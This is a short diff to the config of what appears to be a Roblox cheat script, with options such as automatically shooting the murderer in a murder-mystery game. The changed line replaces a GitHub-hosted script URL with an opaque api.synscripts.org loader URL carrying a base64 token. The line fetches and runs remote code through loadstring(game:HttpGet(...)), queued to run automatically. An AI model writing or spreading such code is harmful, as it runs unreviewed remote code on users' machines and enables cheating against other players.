@@ -123,7 +123,7 @@ Modules.Config = {
     SilentThrow = false,
     AutoShootMurderer = false,
     AutoQueue = true,
-    QueueUrl = 'loadstring(game:HttpGet("https://raw.githubusercontent.com/orialdev/Vision-Hub/refs/heads/main/main.lua"))()',
+    QueueUrl = 'loadstring(game:HttpGet("https://api.synscripts.org/run/eyJpZCI6ImMxYTkyMDhmLWNlYTUtNDEwMi04Yjg0LTU4MWM2MzAzMGYxZSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0="))()',
     NotifyMurderer = false,
     NotifySheriff = false,
     NotifyGunDropped = false,
